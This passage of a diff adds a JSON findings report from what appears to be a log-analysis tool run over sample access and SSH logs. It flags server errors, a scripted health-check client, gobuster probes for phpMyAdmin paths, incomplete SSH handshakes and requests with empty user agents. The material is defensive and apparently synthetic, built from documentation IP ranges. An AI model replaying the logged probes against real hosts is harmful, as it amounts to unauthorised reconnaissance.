+          "line": "10.3.250.53 - - [21/Dec/2026:18:15:00 +0000] \"POST /api/checkout HTTP/1.1\" 500 92 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0\""
+        },
+        {
+          "location": "samples/access.log:2476",
+          "line": "10.2.104.202 - - [21/Dec/2026:18:15:01 +0000] \"POST /api/checkout HTTP/1.1\" 503 394 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148\""
+        },
+        {
+          "location": "samples/access.log:2477",
+          "line": "10.1.226.250 - - [21/Dec/2026:18:15:01 +0000] \"POST /api/checkout HTTP/1.1\" 503 77 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148\""
+        },
+        {
+          "location": "samples/access.log:2479",
+          "line": "10.1.95.104 - - [21/Dec/2026:18:15:02 +0000] \"POST /api/checkout HTTP/1.1\" 500 563 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_user_agent",
+      "severity": "low",
+      "title": "Suspicious user agent (scripted client) from 10.0.0.5",
+      "description": "144 requests with a user agent matching 'scripted client': python-requests/2.32.3.",
+      "ip": "10.0.0.5",
+      "count": 144,
+      "first_seen": "2026-12-21T08:00:00+00:00",
+      "last_seen": "2026-12-21T19:55:00+00:00",
+      "details": {
+        "match": "scripted client",
+        "user_agents": [
+          "python-requests/2.32.3"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1",
+          "line": "10.0.0.5 - - [21/Dec/2026:08:00:00 +0000] \"GET /healthz HTTP/1.1\" 200 17 \"-\" \"python-requests/2.32.3\""
+        },
+        {
+          "location": "samples/access.log:21",
+          "line": "10.0.0.5 - - [21/Dec/2026:08:05:00 +0000] \"GET /healthz HTTP/1.1\" 200 17 \"-\" \"python-requests/2.32.3\""
+        },
+        {
+          "location": "samples/access.log:39",
+          "line": "10.0.0.5 - - [21/Dec/2026:08:10:00 +0000] \"GET /healthz HTTP/1.1\" 200 17 \"-\" \"python-requests/2.32.3\""
+        },
+        {
+          "location": "samples/access.log:57",
+          "line": "10.0.0.5 - - [21/Dec/2026:08:15:00 +0000] \"GET /healthz HTTP/1.1\" 200 17 \"-\" \"python-requests/2.32.3\""
+        },
+        {
+          "location": "samples/access.log:73",
+          "line": "10.0.0.5 - - [21/Dec/2026:08:20:00 +0000] \"GET /healthz HTTP/1.1\" 200 17 \"-\" \"python-requests/2.32.3\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "low",
+      "title": "Possible admin panel probe attempt from 203.0.113.10",
+      "description": "4 requests matching the 'admin panel probe' pattern.",
+      "ip": "203.0.113.10",
+      "count": 4,
+      "first_seen": "2026-12-21T09:30:02+00:00",
+      "last_seen": "2026-12-21T09:30:19+00:00",
+      "details": {
+        "match": "admin panel probe",
+        "sample_paths": [
+          "/phpmyadmin",
+          "/phpmyadmin.bak",
+          "/phpmyadmin.php",
+          "/phpmyadmin.zip"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:329",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:02 +0000] \"GET /phpmyadmin HTTP/1.1\" 404 192 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:359",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:08 +0000] \"GET /phpmyadmin.php HTTP/1.1\" 404 176 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:390",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:14 +0000] \"GET /phpmyadmin.zip HTTP/1.1\" 404 485 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:420",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:19 +0000] \"GET /phpmyadmin.bak HTTP/1.1\" 404 533 \"-\" \"gobuster/3.6\""
+        }
+      ]
+    },
+    {
+      "rule": "ssh_probe",
+      "severity": "low",
+      "title": "SSH probing from 198.51.100.200",
+      "description": "6 connections that never completed the SSH handshake (typical of scanners).",
+      "ip": "198.51.100.200",
+      "count": 6,
+      "first_seen": "2026-12-21T10:00:28+00:00",
+      "last_seen": "2026-12-21T10:04:42+00:00",
+      "details": {},
+      "evidence": [
+        {
+          "location": "samples/auth.log:41",
+          "line": "Dec 21 10:00:28 bastion sshd[5378]: Did not receive identification string from 198.51.100.200 port 55912"
+        },
+        {
+          "location": "samples/auth.log:42",
+          "line": "Dec 21 10:01:26 bastion sshd[5379]: Did not receive identification string from 198.51.100.200 port 43592"
+        },
+        {
+          "location": "samples/auth.log:43",
+          "line": "Dec 21 10:01:58 bastion sshd[5380]: Did not receive identification string from 198.51.100.200 port 36597"
+        },
+        {
+          "location": "samples/auth.log:45",
+          "line": "Dec 21 10:03:12 bastion sshd[5385]: Did not receive identification string from 198.51.100.200 port 40498"
+        },
+        {
+          "location": "samples/auth.log:46",
+          "line": "Dec 21 10:03:42 bastion sshd[5392]: Did not receive identification string from 198.51.100.200 port 55906"
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "low",
+      "title": "Possible admin panel probe attempt from 192.0.2.150",
+      "description": "1 request matching the 'admin panel probe' pattern.",
+      "ip": "192.0.2.150",
+      "count": 1,
+      "first_seen": "2026-12-21T12:44:27+00:00",
+      "last_seen": "2026-12-21T12:44:27+00:00",
+      "details": {
+        "match": "admin panel probe",
+        "sample_paths": [
+          "/phpmyadmin/index.php"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1160",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:27 +0000] \"GET /phpmyadmin/index.php HTTP/1.1\" 404 498 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_user_agent",
+      "severity": "low",
+      "title": "Suspicious user agent (empty user agent) from 198.51.100.200",
+      "description": "1 request sent without a User-Agent header.",
+      "ip": "198.51.100.200",
+      "count": 1,
+      "first_seen": "2026-12-21T13:00:00+00:00",
+      "last_seen": "2026-12-21T13:00:00+00:00",
+      "details": {
+        "match": "empty user agent",
+        "user_agents": [
+          "-"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1229",
+          "line": "198.51.100.200 - - [21/Dec/2026:13:00:00 +0000] \"\\x16\\x03\\x01\\x02\\x00\\x01\" 400 157 \"-\" \"-\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_user_agent",
+      "severity": "low",
+      "title": "Suspicious user agent (empty user agent) from 198.51.100.31",
+      "description": "5 requests sent without a User-Agent header.",
+      "ip": "198.51.100.31",
+      "count": 5,
+      "first_seen": "2026-12-21T17:01:45+00:00",
+      "last_seen": "2026-12-21T17:05:54+00:00",
+      "details": {
+        "match": "empty user agent",
+        "user_agents": [
+          "-"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:2191",
+          "line": "198.51.100.31 - - [21/Dec/2026:17:01:45 +0000] \"GET / HTTP/1.1\" 200 9513 \"-\" \"-\""
+        },
+        {
+          "location": "samples/access.log:2199",
+          "line": "198.51.100.31 - - [21/Dec/2026:17:03:57 +0000] \"GET / HTTP/1.1\" 200 10472 \"-\" \"-\""
+        },
+        {
+          "location": "samples/access.log:2208",
+          "line": "198.51.100.31 - - [21/Dec/2026:17:05:33 +0000] \"GET / HTTP/1.1\" 200 25469 \"-\" \"-\""
+        },
+        {
+          "location": "samples/access.log:2209",
+          "line": "198.51.100.31 - - [21/Dec/2026:17:05:35 +0000] \"GET / HTTP/1.1\" 200 9269 \"-\" \"-\""
+        },
+        {
+          "location": "samples/access.log:2212",
+          "line": "198.51.100.31 - - [21/Dec/2026:17:05:54 +0000] \"GET / HTTP/1.1\" 200 38401 \"-\" \"-\""
+        }
+      ]
+    }
+  ]
+}
